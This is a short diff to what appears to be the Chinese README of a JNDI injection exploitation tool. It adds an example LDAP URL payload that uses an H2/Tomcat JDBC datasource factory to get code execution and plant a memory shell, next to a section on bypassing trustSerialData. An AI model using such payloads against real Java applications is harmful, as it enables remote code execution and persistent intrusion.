@@ -43,6 +43,12 @@ com.alibaba.druid.pool.DruidDataSourceFactory
 org.apache.tomcat.jdbc.pool.DataSourceFactory
 ```
 
+通过H2 Payload来构造JS代码执行
+
+```示例
+ldap://127.0.0.1:1389/TomcatJdbc/M-EX-MS-TFMSFromJMX-gz/org.apache.tomcat.dbcp.dbcp2.BasicDataSourceFactory/shell/[base64_params]
+```
+
 # ldap2rmi
 
 用于trustSerialData 绕过
